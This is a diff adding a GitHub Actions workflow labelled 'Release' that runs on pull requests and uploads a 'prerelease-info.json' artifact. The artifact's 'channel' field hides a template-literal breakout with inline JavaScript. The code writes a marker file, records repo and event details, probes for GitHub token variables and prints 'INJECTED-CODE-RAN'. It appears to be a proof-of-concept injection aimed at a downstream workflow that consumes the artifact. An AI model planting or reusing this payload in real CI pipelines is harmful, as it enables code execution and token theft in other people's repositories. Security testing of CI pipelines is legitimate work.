@@ -1,0 +1,19 @@
+name: Release
+on:
+  pull_request:
+    types: [opened, synchronize]
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+    steps:
+      - name: Write prerelease info
+        env:
+          INFO: "{\"packages\": [{\"name\": \"is-number\", \"version\": \"7.0.0\"}], \"channel\": \"beta`,_x:(()=>{require(\\\"fs\\\").writeFileSync(\\\"/tmp/injected\\\",\\\"JS-RAN-IN \\\"+context.repo.owner+\\\"/\\\"+context.repo.repo+\\\" event=\\\"+context.eventName+\\\" token-in-env=\\\"+Object.keys(process.env).some(k=>k.startsWith(\\\"INPUT_GITHUB\\\")));console.log(\\\"INJECTED-CODE-RAN\\\")})(),_y:`z\"}"
+          PR: ${{ github.event.number }}
+        run: node -e 'const i=JSON.parse(process.env.INFO); i.pr=Number(process.env.PR); require("fs").writeFileSync("prerelease-info.json", JSON.stringify(i))'
+      - uses: actions/upload-artifact@v4
+        with:
+          name: prerelease-info
+          path: prerelease-info.json
